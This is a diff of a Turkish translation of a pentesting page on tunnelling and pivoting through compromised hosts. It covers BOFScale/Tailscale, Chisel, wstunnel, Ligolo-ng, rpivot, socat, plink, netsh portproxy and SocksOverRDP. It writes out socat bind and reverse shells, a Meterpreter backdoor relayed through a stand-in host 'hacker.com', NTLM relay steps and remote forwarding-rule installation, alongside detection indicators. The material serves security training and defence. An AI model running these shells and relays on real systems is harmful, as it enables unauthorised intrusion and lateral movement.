-Hafif istemci, pipe üzerinden Tailscale'in HTTP/1.0 yerel API'sini yeniden oluşturur. Daemon'ın `safesocket` katmanı pipe istemcisini impersonate ettiğinden, pipe'ı `SECURITY_SQOS_PRESENT | SECURITY_IMPERSONATION` ile açar; `Tailscale-Cap: 125` gönderir ve yerel API'yi `up`, `down`, `status`, route advertisement ve shutdown işlemlerine eşler.<sup>[[53]](#references)[[54]](#references)</sup>
+Hafif istemci, bu kanal üzerinden Tailscale'in HTTP/1.0 yerel API'sini yeniden oluşturur. Ardışı `SECURITY_SQOS_PRESENT | SECURITY_IMPERSONATION` ile açar; çünkü arka plan hizmetinin `safesocket` katmanı ardışık düzen istemcisinin kimliğine bürünür, `Tailscale-Cap: 125` gönderir ve yerel API'yi `up`, `down`, `status`, rota duyurusu ve kapatma işlemlerine eşler.<sup>[[53]](#references)[[54]](#references)</sup>
 
 > [!WARNING]
-> Daemon'ın kapanmasını istedikten sonra elle map edilmiş bir Go BOF-PE'yi unload etmeyin: runtime ve garbage collector goroutine'leri, loader'ın belleği unmap etmesinden sonra da çalışmayı sürdürebilir. Son temizlik için `tailscaled`'ı geçici bir process'te çalıştırın ve bu process'i sonlandırın.<sup>[[54]](#references)</sup>
+> Arka plan hizmetinden kapatmasını istedikten sonra elle eşlenmiş bir Go BOF-PE'yi kaldırmayın: çalışma zamanı ve çöp toplayıcı goroutineleri, yükleyicinin eşlemesini kaldırdığı bellekten çalışmayı sürdürebilir. Son temizlik için `tailscaled`'i tek kullanımlık bir süreçte çalıştırın ve bu süreci sonlandırın.<sup>[[54]](#references)</sup>
 
-### Host kaynaklı trafiği userspace SOCKS5 üzerinden köprüleme
+### <span class="translation-source-anchor" id="bridge-host-originated-traffic-through-userspace-socks5"></span>Kullanıcı alanı SOCKS5 ile ana bilgisayardan kaynaklanan trafiği köprüleme
 
-Gelen tailnet bağlantıları ve duyurulan subnet route'ları userspace network stack içinde çalışır, ancak saldırıya uğramış host'taki normal process'lerin overlay'e giden bir OS route'u yoktur. Bu nedenle `socksportfwd`, victim'a bakan bir TCP portunu dinler, daemon'ın `0.0.0.0:1080` listener'ı ile SOCKS5 `NO AUTH` anlaşması yapar, tailnet hedefi için `CONNECT` isteği gönderir ve her iki yöndeki trafiği asenkron olarak aktarır. Hedef bir MagicDNS adı olduğunda `ATYP_DOMAIN` kullanır; böylece `tailscaled` adı, Windows resolver'ına açığa çıkarmadan çözer.<sup>[[53]](#references)[[54]](#references)</sup>
+Gelen tailnet bağlantıları ve duyurulan alt ağ rotaları kullanıcı alanı ağ yığını içinde çalışır; ancak ele geçirilmiş ana bilgisayardaki normal süreçlerin örtüşen ağa giden bir işletim sistemi rotası yoktur. Bu nedenle `socksportfwd`, kurban tarafına bakan bir TCP bağlantı noktasını dinler, arka plan hizmetinin `0.0.0.0:1080` dinleyicisiyle SOCKS5 `NO AUTH` anlaşmasını yapar, bir tailnet hedefine yönelik `CONNECT` isteği gönderir ve her iki yöndeki trafiği eşzamansız olarak aktarır. Hedef bir MagicDNS adı olduğunda `ATYP_DOMAIN` kullanır; böylece adı Windows çözümleyicisine açığa çıkarmadan `tailscaled` çözümler.<sup>[[53]](#references)[[54]](#references)</sup>
 
-Aşağıda operatör için asgari bir akış gösterilmiştir; bu CDN tasarımını kullanabilmek için hem operatör node'u hem de implant yamalanmış binary'leri kullanmalıdır, çünkü standart Tailscale bu tasarımdan geçemez.<sup>[[53]](#references)[[54]](#references)</sup>
+Aşağıda temel bir operatör akışı gösterilmiştir; CDN tasarımında stok Tailscale kullanılamayacağından hem operatör düğümü hem de implant yamalı ikili dosyaları kullanmalıdır.<sup>[[53]](#references)[[54]](#references)</sup>
 
 ```bash
 HEADSCALE_HOSTNAME=<cdn-hostname> docker compose up
@@ -306,17 +306,17 @@ tailscale --socket '\\.\pipe\<uuid>' set --advertise-routes <victim-cidr>
 socksportfwd --t <operator-magicdns-name> --tp 8888 --p 8888
 ```
 
-Local forward, görünen authentication listener'ı relay tool'dan ayırabilir: bir makineyi ele geçirilmiş host'un bağlı portuna authentication yapmaya zorlayın, bağlantıyı tailnet üzerinden `ntlmrelayx`'e iletin ve ardından AD CS, LDAP, HTTP, SMB veya uyumlu başka bir hedefe relay edin. Zafiyete özgü aşamalar için [WebDAV NTLM coercion](../windows-hardening/ntlm/places-to-steal-ntlm-creds.md#webdav-auth-coercion--credential-validation-via-davclntdlldavsetcookie) ve [ESC8 relay to AD CS](../windows-hardening/active-directory-methodology/ad-certificates/domain-escalation.md#ntlm-relay-to-ad-cs-http-endpoints--esc8) bölümlerine bakın; BOFScale yalnızca taşıma katmanıdır.<sup>[[54]](#references)</sup>
+Yerel yönlendirme, görünürdeki kimlik doğrulama dinleyicisini aktarım aracından ayırabilir: bir makineyi ele geçirilmiş ana bilgisayarın bağlı bağlantı noktasında kimlik doğrulamaya zorlayın, bu trafiği tailnet üzerinden `ntlmrelayx`'e yönlendirin ve ardından AD CS, LDAP, HTTP, SMB veya uyumlu başka bir hedefe aktarın. Güvenlik açığına özgü aşamalar için [WebDAV NTLM zorlama](../windows-hardening/ntlm/places-to-steal-ntlm-creds.md#webdav-auth-coercion--credential-validation-via-davclntdlldavsetcookie) ve [AD CS'ye ESC8 aktarması](../windows-hardening/active-directory-methodology/ad-certificates/domain-escalation.md#ntlm-relay-to-ad-cs-http-endpoints--esc8) sayfalarına bakın; BOFScale yalnızca aktarım aracıdır.<sup>[[54]](#references)</sup>
 
-### Tespit
+### <span class="translation-source-anchor" id="detection"></span>Tespit
 
-Tek bir zayıf gösterge yerine bu göstergelerin birlikteliğini arayın: normalde Go tabanlı olmayan bir süreçte Go runtime, izinleri geniş olan `D:(A;;GA;;;WD)` SDDL'sine sahip bir UUID pipe, beklenmeyen bir `0.0.0.0:1080` SOCKS listener'ı ve CDN adreslerine yönelik uzun süreli TLS WebSocket bağlantıları. TLS inspection kullanılıyorsa, sahibi yetkili bir `tailscaled` service olmayan süreçlerde `Sec-WebSocket-Protocol: derp` veya `ts2021` değerlerini işaretleyin. Repository'deki `bofscale.yar` kuralları, BOF-PE bileşenlerinin üçünün de memory imzalarını sağlar.<sup>[[53]](#references)[[54]](#references)</sup>
+Tek bir zayıf gösterge yerine göstergelerin birleşimini araştırın: normalde Go tabanlı olmayan bir süreçte Go çalışma zamanı, izinleri geniş SDDL'ye sahip bir UUID ardışık düzeni `D:(A;;GA;;;WD)`, beklenmeyen bir `0.0.0.0:1080` SOCKS dinleyicisi ve CDN adreslerine uzun süreli TLS WebSocket bağlantıları. TLS incelemesi yapılıyorsa, sahibi yetkili bir `tailscaled` hizmeti olmayan süreçlerde `Sec-WebSocket-Protocol: derp` veya `ts2021` değerlerini işaretleyin. Depodaki `bofscale.yar` kuralları, üç BOF-PE bileşeninin tümü için bellek imzaları sağlar.<sup>[[53]](#references)[[54]](#references)</sup>
 
 ## reGeorg
 
 [https://github.com/sensepost/reGeorg](https://github.com/sensepost/reGeorg)
 
-Proje, `tunnel.aspx`, `tunnel.ashx`, `tunnel.jsp` ve `tunnel.php` gibi web tunnel endpoint'leri sağlar; yerel proxy'yi başlatmadan önce desteklenen endpoint'lerden birini yükleyin.<sup>[[15]](#references)</sup>
+Proje, `tunnel.aspx`, `tunnel.ashx`, `tunnel.jsp` ve `tunnel.php` gibi web tüneli uç noktaları sağlar; yerel proxy'yi başlatmadan önce desteklenen uç noktalardan birini yükleyin.<sup>[[15]](#references)</sup>
 
 ```bash
 python reGeorgSocksProxy.py -p 8080 -u http://upload.sensepost.net:8080/tunnel/tunnel.jsp
@@ -324,8 +324,8 @@ python reGeorgSocksProxy.py -p 8080 -u http://upload.sensepost.net:8080/tunnel/t
 
 ## Chisel
 
-[https://github.com/jpillora/chisel](https://github.com/jpillora/chisel) adresindeki releases sayfasından indirebilirsiniz.\
-Chisel, SSH korumalı bir bağlantı kullanarak TCP/UDP trafiğini HTTP üzerinden taşır; uyumlu client/server derlemelerini kullanın ve seçilen release'in komut sözdizimini doğrulayın.<sup>[[16]](#references)</sup>
+Bunu [https://github.com/jpillora/chisel](https://github.com/jpillora/chisel)\
+Chisel'in sürümler sayfasından indirebilirsiniz. Chisel, SSH korumalı bir bağlantı kullanarak TCP/UDP trafiğini HTTP üzerinden taşır; uyumlu istemci/sunucu derlemelerini kullanın ve seçtiğiniz sürümün komut söz dizimini doğrulayın.<sup>[[16]](#references)</sup>
 
 ### socks
 
@@ -338,7 +338,7 @@ Chisel, SSH korumalı bir bağlantı kullanarak TCP/UDP trafiğini HTTP üzerind
 ./chisel client -v 10.10.10.10:8080 socks #Attacker
 ```
 
-### Port yönlendirme
+### <span class="translation-source-anchor" id="port-forwarding"></span>Bağlantı noktası yönlendirme
 
 ```bash
 ./chisel_1.7.6_linux_amd64 server -p 12312 --reverse #Server -- Attacker
@@ -347,11 +347,11 @@ Chisel, SSH korumalı bir bağlantı kullanarak TCP/UDP trafiğini HTTP üzerind
 
 ## wstunnel
 
-[`wstunnel`](https://github.com/erebe/wstunnel), statik veya dinamik yönlendirmeleri WebSocket, HTTP/2 ya da WebTransport (QUIC üzerinden HTTP/3) üzerinden taşır. Güncel derlemeler hem forward hem reverse modlarında TCP, UDP, Unix soketlerini, stdio'yu, SOCKS5'i, HTTP proxy'lemeyi ve Linux şeffaf proxy dinleyicilerini destekler.<sup>[[52]](#references)</sup>
+[`wstunnel`](https://github.com/erebe/wstunnel), statik veya dinamik yönlendirmeleri WebSocket, HTTP/2 ya da WebTransport (QUIC üzerinden HTTP/3) üzerinden taşır. Güncel derlemeler TCP, UDP, Unix soketleri, stdio, SOCKS5, HTTP proxy kullanımı ve Linux şeffaf proxy dinleyicilerini hem ileri hem de ters modlarda destekler.<sup>[[52]](#references)</sup>
 
-### Reverse SOCKS5 pivot
+### <span class="translation-source-anchor" id="reverse-socks5-pivot"></span>Ters SOCKS5 pivotu
 
-Sunucuyu saldırgan makinesinde çalıştırın ve `-R` ile pivot'un dışarıya bağlantı kurmasını sağlayın. Bu yönde SOCKS5 dinleyicisi **sunucuda** oluşturulurken istenen bağlantılar **istemci/pivot** ağından başlatılır.<sup>[[52]](#references)</sup>
+Sunucuyu saldırgan makinede çalıştırın ve `-R` ile pivotun dışarı doğru bağlantı kurmasını sağlayın. Bu yönde SOCKS5 dinleyicisi **sunucuda** oluşturulur; istenen bağlantılar ise **istemci/pivot** ağından başlatılır.<sup>[[52]](#references)</sup>
 
 ```bash
 # Attacker: use a certificate valid for pivot.example
@@ -365,29 +365,29 @@ wstunnel client --tls-verify-certificate \
 proxychains nmap -n -Pn -sT -p 445,3389 10.10.10.0/24
 ```
 
-Reverse static forward aynı yönü kullanır. Örneğin aşağıdaki, pivot tarafından erişilebilen `10.10.10.20:445` adresini saldırganın loopback arayüzündeki `8445` portunda erişime açar:<sup>[[52]](#references)</sup>
+Ters statik yönlendirme de aynı yönü kullanır. Örneğin aşağıdaki komut, pivotun erişebildiği `10.10.10.20:445` adresini saldırganın loopback'indeki `8445` bağlantı noktasında kullanıma açar:<sup>[[52]](#references)</sup>
 
 ```bash
 wstunnel client --tls-verify-certificate \
   -R 'tcp://127.0.0.1:8445:10.10.10.20:445' wss://pivot.example:443
 ```
 
-### Egress ve taşıma ayrıntıları
+### <span class="translation-source-anchor" id="egress-and-transport-details"></span>Dış bağlantı ve aktarım ayrıntıları
 
-- Açık bir HTTP proxy üzerinden geçmek için istemciye `-p http://user:pass@proxy:8080` ekleyin. `curl` gibi istemcilerde `socks5h://127.0.0.1:1080` kullanın (veya uygulamada proxied DNS’i etkinleştirin); böylece dahili adlar yerel resolver’a sızmak yerine tünelin ötesinde çözümlenir.<sup>[[52]](#references)</sup>
-- `wss://`, TLS korumalı WebSocket’i seçer. `https://` kullanan bir istemci HTTP/2’yi seçer; ancak reverse proxy/CDN’lerdeki buffering veya HTTP/1 dönüşümü çift yönlü akışı genellikle bozar. Bu modu test ederken wstunnel sunucusunu doğrudan erişime açın.<sup>[[52]](#references)</sup>
-- `wts://`, QUIC üzerinden WebTransport’ı seçer. Sunucuyu `--enable-webtransport` (veya `wts://` dinleme URL’si) ile başlatın ve dinleme portunda UDP’ye izin verin. Bu mod, geleneksel bir HTTP `CONNECT` proxy’sinden geçemez; çünkü bu proxy TCP taşır.<sup>[[52]](#references)</sup>
+- Açık bir HTTP proxy'sinden geçmek için istemciye `-p http://user:pass@proxy:8080` ekleyin. İç ağ adlarının yerel çözümleyiciye sızmak yerine tünelin ötesinde çözümlenmesi için `socks5h://127.0.0.1:1080` adresini `curl` gibi istemcilerde kullanın (veya uygulamada proxy üzerinden DNS çözümlemesini etkinleştirin).<sup>[[52]](#references)</sup>
+- `wss://`, TLS korumalı WebSocket'i seçer. `https://` istemcisi HTTP/2'yi seçer; ancak ters proxy/CDN'lerin arabelleğe alması veya HTTP/1'e dönüştürmesi çift yönlü akışı genellikle bozar. Bu modu test ederken wstunnel sunucusunu doğrudan kullanıma açın.<sup>[[52]](#references)</sup>
+- `wts://`, QUIC üzerinden WebTransport'u seçer. Sunucuyu `--enable-webtransport` seçeneğiyle (veya `wts://` dinleme URL'siyle) başlatın ve dinleme bağlantı noktasında UDP'ye izin verin. Bu mod, geleneksel bir HTTP `CONNECT` proxy'sinden geçemez; çünkü bu proxy TCP taşır.<sup>[[52]](#references)</sup>
 
 > [!WARNING]
-> Upstream proje, gömülü self-signed sertifikanın gizlilik koruması olarak görülmemesi konusunda uyarıyor. Geçerli bir özel sertifikayı `--tls-verify-certificate` (veya mTLS) ile kullanmayı tercih edin, uzaktan erişim kasıtlı değilse proxy dinleyicilerini loopback üzerinde tutun ve gizlilik önemli olduğunda zaten güvenli olan protokolleri tünelleyin.<sup>[[52]](#references)</sup>
+> Üst proje, kendi içinde bulunan kendinden imzalı sertifikanın gizlilik koruması olarak değerlendirilmemesi gerektiği konusunda uyarıyor. Geçerli bir özel sertifika ile `--tls-verify-certificate` seçeneğini (veya mTLS'yi) tercih edin; uzaktan erişim bilerek kullanılmıyorsa proxy dinleyicilerini loopback üzerinde tutun ve gizliliğin önemli olduğu durumlarda hâlihazırda güvenli olan protokolleri tünelleyin.<sup>[[52]](#references)</sup>
 
 ## Ligolo-ng
 
 [https://github.com/nicocha30/ligolo-ng](https://github.com/nicocha30/ligolo-ng)
 
-Ligolo-ng hızlı başlangıç kılavuzu; proxy üzerinde bir TUN arayüzü, agent için sertifika parmak izi doğrulaması ve tünellenen ağ için rota yapılandırması belgeliyor.<sup>[[17]](#references)</sup>
+Ligolo-ng hızlı başlangıç kılavuzu, proxy üzerinde bir TUN arayüzünü, aracı için sertifika parmak izi doğrulamasını ve tünellenen ağ için rota yapılandırmasını açıklar.<sup>[[17]](#references)</sup>
 
-### Tünelleme
+### <span class="translation-source-anchor" id="tunneling"></span>Tünelleme
 
 ```bash
 # Start proxy server and automatically generate self-signed TLS certificates -- Attacker
@@ -411,9 +411,9 @@ interface_add_route --name "ligolo" --route <network_address_agent>/<netmask_age
 interface_list
 ```
 
-### Agent Bağlama ve Dinleme
+### <span class="translation-source-anchor" id="agent-binding-and-listening"></span>Aracıyı Bağlama ve Dinleme
 
-Ligolo-ng, agent üzerinde proxy tarafındaki bir adrese yönlendirme yapan dinleyiciler ekleyebilir ve ayrılmış `240.0.0.0/4` aralığı, agent üzerindeki yerel hizmetlere erişmek için yönlendirilebilir.<sup>[[18]](#references)[[19]](#references)</sup>
+Ligolo-ng, proxy tarafındaki bir adrese yönlendirme yapmak üzere aracı üzerinde dinleyiciler ekleyebilir. Ayrıca, aracıdaki yerel hizmetlere erişmek için ayrılmış `240.0.0.0/4` aralığına rota eklenebilir.<sup>[[18]](#references)[[19]](#references)</sup>
 
 ```bash
 # Establish a tunnel from the proxy server to the agent
@@ -423,7 +423,7 @@ listener_add --addr 0.0.0.0:30000 --to 127.0.0.1:10000 --tcp
 listener_list
 ```
 
-### Ajanın Yerel Portlarına Erişim
+### <span class="translation-source-anchor" id="access-agents-local-ports"></span>Aracının Yerel Bağlantı Noktalarına Erişin
 
 ```bash
 # Establish a tunnel from the proxy server to the agent
@@ -435,7 +435,7 @@ interface_add_route --name "ligolo" --route 240.0.0.1/32
 
 [https://github.com/klsecservices/rpivot](https://github.com/klsecservices/rpivot)
 
-Rpivot, kurban makineden ters tüneli başlatır ve saldırganın loopback adresinde bir SOCKS4 proxy sunar; README dosyasında NTLM proxy kimlik bilgileri ve hash seçenekleri de açıklanır.<sup>[[20]](#references)</sup>
+Rpivot, ters tüneli kurban makineden başlatır ve saldırganın loopback adresinde bir SOCKS4 proxy'si kullanıma açar. README dosyasında NTLM proxy kimlik bilgileri ve karma seçenekleri de açıklanır.<sup>[[20]](#references)</sup>
 
 ```bash
 attacker> python server.py --server-port 9999 --server-ip 0.0.0.0 --proxy-ip 127.0.0.1 --proxy-port 1080
@@ -445,7 +445,7 @@ attacker> python server.py --server-port 9999 --server-ip 0.0.0.0 --proxy-ip 127
 victim> python client.py --server-ip <rpivot_server_ip> --server-port 9999
 ```
 
-Pivot through **NTLM proxy**
+**NTLM proxy'si** üzerinden pivot yapın
 
 ```bash
 victim> python client.py --server-ip <rpivot_server_ip> --server-port 9999 --ntlm-proxy-ip <proxy_ip> --ntlm-proxy-port 8080 --domain CONTOSO.COM --username Alice --password P@ssw0rd
@@ -459,35 +459,35 @@ victim> python client.py --server-ip <rpivot_server_ip> --server-port 9999 --ntl
 
 [https://github.com/andrew-d/static-binaries](https://github.com/andrew-d/static-binaries)
 
-Socat; `TCP-LISTEN`, `EXEC`, `SOCKS4A`, `OPENSSL` ve `PROXY` gibi adres türlerini bir araya getirir; aşağıdaki örnekler, belgelenmiş bu uç noktaları birleştirir.<sup>[[21]](#references)</sup>
+Socat, `TCP-LISTEN`, `EXEC`, `SOCKS4A`, `OPENSSL` ve `PROXY` gibi adres türlerini bir araya getirir; aşağıdaki örnekler bu belgelenmiş uç noktaları birleştirir.<sup>[[21]](#references)</sup>
 
-### Bind shell
+### <span class="translation-source-anchor" id="bind-shell"></span>Bağlanan kabuk
 
 ```bash
 victim> socat TCP-LISTEN:1337,reuseaddr,fork EXEC:bash,pty,stderr,setsid,sigint,sane
 attacker> socat FILE:`tty`,raw,echo=0 TCP4:<victim_ip>:1337
 ```
 
-### Reverse shell
+### <span class="translation-source-anchor" id="reverse-shell"></span>Ters kabuk
 
 ```bash
 attacker> socat TCP-LISTEN:1337,reuseaddr FILE:`tty`,raw,echo=0
 victim> socat TCP4:<attackers_ip>:1337 EXEC:bash,pty,stderr,setsid,sigint,sane
 ```
 
-### Port2Port
+### <span class="translation-source-anchor" id="port2port-2"></span>Port2Port
 
 ```bash
 socat TCP4-LISTEN:<lport>,fork TCP4:<redirect_ip>:<rport> &
 ```
 
-### SOCKS üzerinden Port2Port
+### <span class="translation-source-anchor" id="port2port-through-socks"></span>Socks üzerinden Port2Port
 
 ```bash
 socat TCP4-LISTEN:1234,fork SOCKS4A:127.0.0.1:google.com:80,socksport=5678
 ```
 
-### SSL Socat Üzerinden Meterpreter
+### <span class="translation-source-anchor" id="meterpreter-through-ssl-socat"></span>SSL Socat üzerinden Meterpreter
 
 ```bash
 #Create meterpreter backdoor to port 3333 and start msfconsole listener in that port
@@ -499,7 +499,7 @@ victim> socat.exe TCP-LISTEN:2222 OPENSSL,verify=1,cert=client.pem,cafile=server
 #Execute the meterpreter
 ```
 
-Victim'in konsolunda son satır yerine bu satırı çalıştırarak socat'ın belgelenmiş `PROXY` adres türüyle **kimlik doğrulaması gerektirmeyen bir proxy** üzerinden geçiş yapabilirsiniz.<sup>[[21]](#references)</sup>
+Kurbanın konsolunda son komut yerine bu satırı çalıştırarak socat'ın belgelenmiş `PROXY` adres türüyle **kimlik doğrulaması gerektirmeyen bir proxy** üzerinden geçiş yapabilirsiniz.<sup>[[21]](#references)</sup>
 
 ```bash
 OPENSSL,verify=1,cert=client.pem,cafile=server.crt,connect-timeout=5|PROXY:hacker.com:443,connect-timeout=5|TCP:proxy.lan:8080,connect-timeout=5
@@ -507,7 +507,7 @@ OPENSSL,verify=1,cert=client.pem,cafile=server.crt,connect-timeout=5|PROXY:hacke
 
 [https://funoverip.net/2011/01/reverse-ssl-backdoor-with-socat-and-metasploit/](https://funoverip.net/2011/01/reverse-ssl-backdoor-with-socat-and-metasploit/)
 
-### SSL Socat Tüneli
+### <span class="translation-source-anchor" id="ssl-socat-tunnel"></span>SSL Socat Tüneli
 
 **/bin/sh konsolu**
 
@@ -527,9 +527,9 @@ attacker-listener> socat OPENSSL-LISTEN:433,reuseaddr,cert=server.pem,cafile=cli
 victim> socat STDIO OPENSSL-CONNECT:localhost:433,cert=client.pem,cafile=server.crt
 ```
 
-### Remote Port2Port
+### <span class="translation-source-anchor" id="remote-port2port-1"></span>Uzak Port2Port
 
-Yerel SSH portunu (22), saldırgan ana makinesinin 443 portuna bağlayın.
+Yerel SSH portunu (22), saldırganın ana makinesindeki 443 numaralı porta bağlayın
 
 ```bash
 attacker> sudo socat TCP4-LISTEN:443,reuseaddr,fork TCP4-LISTEN:2222,reuseaddr #Redirect port 2222 to port 443 in localhost
@@ -541,9 +541,9 @@ attacker> ssh localhost -p 2222 -l www-data -i vulnerable #Connects to the ssh o
 
 Plink, PuTTY'nin komut satırı bağlantı aracıdır ve `ssh`'ye benzer SSH yönlendirme seçenekleri sunar.<sup>[[22]](#references)</sup>
 
-SSH portu için büyük `-P` kullanın. `-pw` uyumluluk amacıyla korunmuştur ancak parolayı işlem listesinde gösterir; mümkün olduğunda anahtar kimlik doğrulamasını veya `-pwfile` seçeneğini tercih edin.<sup>[[22]](#references)[[23]](#references)</sup>
+SSH portu için büyük harfli `-P` kullanın. `-pw` geriye dönük uyumluluk için korunmuştur ancak parolayı işlem listesinde açığa çıkarır; mümkün olduğunda anahtar kimlik doğrulamasını veya `-pwfile`'ı tercih edin.<sup>[[22]](#references)[[23]](#references)</sup>
 
-Bu binary kurban makinede çalıştırılacağından ve bir SSH istemcisi olduğundan, ters bağlantı için SSH servisini ve portunu açın; aşağıdaki örnek, yerel olarak erişilebilen bir portu saldırganın makinesine yönlendirmek için `-R` kullanır.<sup>[[22]](#references)</sup>
+Bu ikili kurban makinede çalıştırılacağından ve bir SSH istemcisi olduğundan, ters bağlantı için SSH hizmetini ve portunu açın; aşağıdaki örnekte yerel olarak erişilebilen bir portu saldırganın makinesine yönlendirmek için `-R` kullanılır.<sup>[[22]](#references)</sup>
 
 ```bash
 echo y | plink.exe -l <Our_valid_username> -pw <valid_password> [-P <port>] -R <port_ in_our_host>:<next_ip>:<final_port> <your_ip>
@@ -552,9 +552,9 @@ echo y | plink.exe -l root -pw password [-P 2222] -R 9090:127.0.0.1:9090 10.11.0
 
 ## Windows netsh
 
-### Port2Port
+### <span class="translation-source-anchor" id="port2port-3"></span>Port2Port
 
-Kalıcı `portproxy` kuralları oluştururken veya değiştirirken, host'un gerektirdiği izinlere sahip bir context kullanın. Microsoft, aşağıda kullanılan `v4tov4` ekleme, görüntüleme ve silme biçimlerini belgeliyor.<sup>[[24]](#references)</sup>
+Kalıcı `portproxy` kuralları oluştururken veya değiştirirken ana makinenin gerektirdiği izinlere sahip bir bağlam kullanın. Microsoft, aşağıda kullanılan `v4tov4` ekleme, görüntüleme ve silme biçimlerini belgeliyor.<sup>[[24]](#references)</sup>
 
 ```bash
 netsh interface portproxy add v4tov4 listenaddress= listenport= connectaddress= connectport= protocol=tcp
@@ -566,35 +566,35 @@ netsh interface portproxy show v4tov4
 netsh interface portproxy delete v4tov4 listenaddress=0.0.0.0 listenport=4444
 ```
 
-### Zamanlanmış görev aracılığıyla `portproxy` dağıtma
+### <span class="translation-source-anchor" id="deploying-portproxy-through-a-scheduled-task"></span>Zamanlanmış görev aracılığıyla `portproxy` dağıtma
 
-Yönetici kimlik bilgileri mevcut olduğunda, uzaktan Görev Zamanlayıcı yürütmesi özel bir relay yüklemeden yerel bir yönlendirme kuralı yükleyebilir. Örneğin, [Impacket `atexec`](../windows-hardening/lateral-movement/atexec.md) bir pivotun TCP/443'ü dinlemesini ve bağlantıyı dahili bir SMB hizmetine iletmesini sağlayabilir.<sup>[[57]](#references)[[58]](#references)</sup>
+Yönetici kimlik bilgileri mevcutsa, Uzak Görev Zamanlayıcı yürütmesi özel bir aktarıcı yüklemeden yerel bir yönlendirme kuralı kurabilir. Örneğin, [Impacket `atexec`](../windows-hardening/lateral-movement/atexec.md), bir pivotun TCP/443 üzerinde dinlemesini ve bağlantıyı dahili bir SMB hizmetine aktarmasını sağlayabilir.<sup>[[57]](#references)[[58]](#references)</sup>
 
 ```bash
 atexec.py 'DOMAIN/USER:PASSWORD'@<PIVOT> \
   'netsh interface portproxy add v4tov4 listenport=443 connectaddress=10.0.12.101 connectport=445'
 ```
 
-Kural kalıcıdır; bu nedenle `netsh interface portproxy show v4tov4` komutuyla listeleyin ve testten sonra açıkça kaldırın. `portproxy` yalnızca yönlendirme sağlar; ana bilgisayarın güvenlik duvarı da dinleme bağlantı noktasına izin vermelidir.<sup>[[24]](#references)</sup>
+Kural kalıcıdır; bu nedenle `netsh interface portproxy show v4tov4` ile listeleyin ve test ettikten sonra açıkça kaldırın. `portproxy`'nin yalnızca yönlendirme sağladığını unutmayın; ana makinenin güvenlik duvarı da dinleme portuna izin vermelidir.<sup>[[24]](#references)</sup>
 
-## SocksOverRDP & Proxifier
+## <span class="translation-source-anchor" id="socksoverrdp--proxifier"></span>SocksOverRDP ve Proxifier
 
-**Sistem üzerinden RDP erişiminizin** olması gerekir.\
-İndirin:
+**Sistem üzerinde RDP erişiminiz** olmalıdır.\
+İndir:
 
-SocksOverRDP, mevcut bir RDP oturumu üzerinden SOCKS5 bağlantısı taşımak için Remote Desktop Dynamic Virtual Channels kullanır; istemci eklentisi `127.0.0.1:1080` adresinde dinlerken sunucu bileşeni RDP hedefinde çalışır.<sup>[[25]](#references)</sup>
+SocksOverRDP, mevcut bir RDP oturumu üzerinden SOCKS5 bağlantısı taşımak için Uzak Masaüstü Dinamik Sanal Kanallarını kullanır; istemci eklentisi `127.0.0.1:1080` adresinde dinlerken sunucu bileşeni RDP hedefinde çalışır.<sup>[[25]](#references)</sup>
 
-1. [SocksOverRDP x64 Binaries](https://github.com/nccgroup/SocksOverRDP/releases) - Bu araç, Windows'un Remote Desktop Service özelliğindeki `Dynamic Virtual Channels` (`DVC`) bileşenini kullanır. DVC, **paketlerin RDP bağlantısı üzerinden tünellenmesinden** sorumludur.
-2. [Proxifier Portable Binary](https://www.proxifier.com/download/#win-tab)
+1. [SocksOverRDP x64 İkili Dosyaları](https://github.com/nccgroup/SocksOverRDP/releases) - Bu araç, Windows'un Uzak Masaüstü Hizmeti özelliğindeki `Dynamic Virtual Channels` (`DVC`) kullanır. DVC, **paketleri RDP bağlantısı üzerinden tünellemekten** sorumludur.
+2. [Proxifier Taşınabilir İkili Dosyası](https://www.proxifier.com/download/#win-tab)
 
-İstemci bilgisayarınızda **`SocksOverRDP-Plugin.dll`** dosyasını şöyle yükleyin:
+İstemci bilgisayarınızda **`SocksOverRDP-Plugin.dll`** 'yi şu şekilde yükleyin:
 
 ```bash
 # Load SocksOverRDP.dll using regsvr32.exe
 C:\SocksOverRDP-x64> regsvr32.exe SocksOverRDP-Plugin.dll
 ```
 
-Artık **`mstsc.exe`** kullanarak **RDP** üzerinden **kurban** makineye **bağlanabiliriz**. **SocksOverRDP eklentisinin etkin olduğunu** belirten bir **istem** almalıyız; eklenti **127.0.0.1:1080** adresinde **dinleme** yapacaktır.
+Artık **kurban** makineye **RDP** üzerinden **`mstsc.exe`** kullanarak **bağlanabiliriz** , ve **SocksOverRDP eklentisinin etkin olduğunu** belirten bir **istem** almalı; eklenti **127.0.0.1:1080** adresini **dinleyecektir** .
 
 **RDP** üzerinden **bağlanın** ve `SocksOverRDP-Server.exe` ikili dosyasını kurban makineye yükleyip çalıştırın:
 
@@ -602,27 +602,27 @@ Artık **`mstsc.exe`** kullanarak **RDP** üzerinden **kurban** makineye **bağl
 C:\SocksOverRDP-x64> SocksOverRDP-Server.exe
 ```
 
-Şimdi, (saldırgan) makinenizde 1080 numaralı portun dinlemede olduğunu doğrulayın:
+Şimdi kendi makinenizde (saldırgan makinesi) 1080 numaralı bağlantı noktasının dinlemede olduğunu doğrulayın:
 
 ```
 netstat -antb | findstr 1080
 ```
 
-Artık trafiği bu port üzerinden proxy'lemek için [**Proxifier**](https://www.proxifier.com/) kullanabilirsiniz.<sup>[[26]](#references)</sup>
+Artık trafiği bu bağlantı noktası üzerinden yönlendirmek için [**Proxifier**](https://www.proxifier.com/) kullanabilirsiniz.<sup>[[26]](#references)</sup>
 
-### RDP sanal kanal avcılığı
+### <span class="translation-source-anchor" id="rdp-virtual-channel-hunting"></span>RDP sanal kanal avcılığı
 
-[`rdp2tcp`](../network-services-pentesting/pentesting-rdp.md#rdp-virtual-channel-tunneling) başka bir RDP sanal kanal tünelidir; varsayılan kanal adı `rdp2tcp` olsa da operatör farklı bir ad seçebilir.<sup>[[56]](#references)</sup> Kanal oluşturma ve kapatma işlemleri `Microsoft-Windows-RemoteDesktopServices-RdpCoreTS/Operational` içinde sırasıyla **132** ve **148** olay kimlikleriyle kaydedilir. `rdp2tcp` ve nadir/rastgele kanal adlarını arayın, ardından bunları `XPSRD`, `cliprdr` ve `Microsoft::Windows::RDS::DisplayControl` gibi beklenen kanallarla karşılaştırın.<sup>[[58]](#references)</sup>
